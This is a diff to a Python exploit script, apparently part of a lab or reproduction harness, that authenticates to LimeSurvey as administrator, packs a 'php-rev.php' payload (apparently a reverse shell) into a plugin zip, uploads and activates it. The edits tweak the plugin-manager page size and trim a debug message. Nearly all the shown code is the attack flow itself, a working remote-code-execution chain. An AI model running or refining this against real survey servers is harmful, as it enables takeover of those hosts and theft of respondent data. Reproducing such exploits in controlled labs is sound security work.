@@ -267,7 +267,7 @@ def main() -> None:
         timeout=30,
     )
     require(login.status_code == 200, "LimeSurvey administrator authentication failed")
-    manager_url = SURVEY + "/index.php/admin/pluginmanager?sa=index"
+    manager_url = SURVEY + "/index.php/admin/pluginmanager?sa=index&pageSize=100"
     manager = survey_session.get(manager_url, timeout=30)
     require(
         manager.status_code == 200
@@ -314,7 +314,7 @@ def main() -> None:
         archive.write(FIXTURE / "config.xml", "config.xml")
         archive.writestr("php-rev.php", php_payload)
 
-    manager_url = SURVEY + "/index.php/admin/pluginmanager?sa=index"
+    manager_url = SURVEY + "/index.php/admin/pluginmanager?sa=index&pageSize=100"
     manager = survey_session.get(manager_url, timeout=30)
     with plugin_zip.open("rb") as plugin_file:
         upload = survey_session.post(
@@ -367,7 +367,7 @@ def main() -> None:
                     break
         if plugin_id:
             break
-    require(plugin_id is not None, "Installed Y1LD1R1M plugin was not present in the PluginManager grid; install_status=" + str(install.status_code) + "; install_url=" + str(install.url) + "; manager_status=" + str(manager.status_code) + "; manager_url=" + str(manager.url) + "; login_form=" + str("name=\"user\"" in manager.text) + "; manager_tail=" + " ".join(manager.text[-1800:].split()))
+    require(plugin_id is not None, "Installed Y1LD1R1M plugin was not present in the PluginManager grid; install_status=" + str(install.status_code) + "; install_url=" + str(install.url) + "; manager_status=" + str(manager.status_code) + "; manager_url=" + str(manager.url))
 
     activation = survey_session.post(
         SURVEY + "/index.php/admin/pluginmanager?sa=activate",
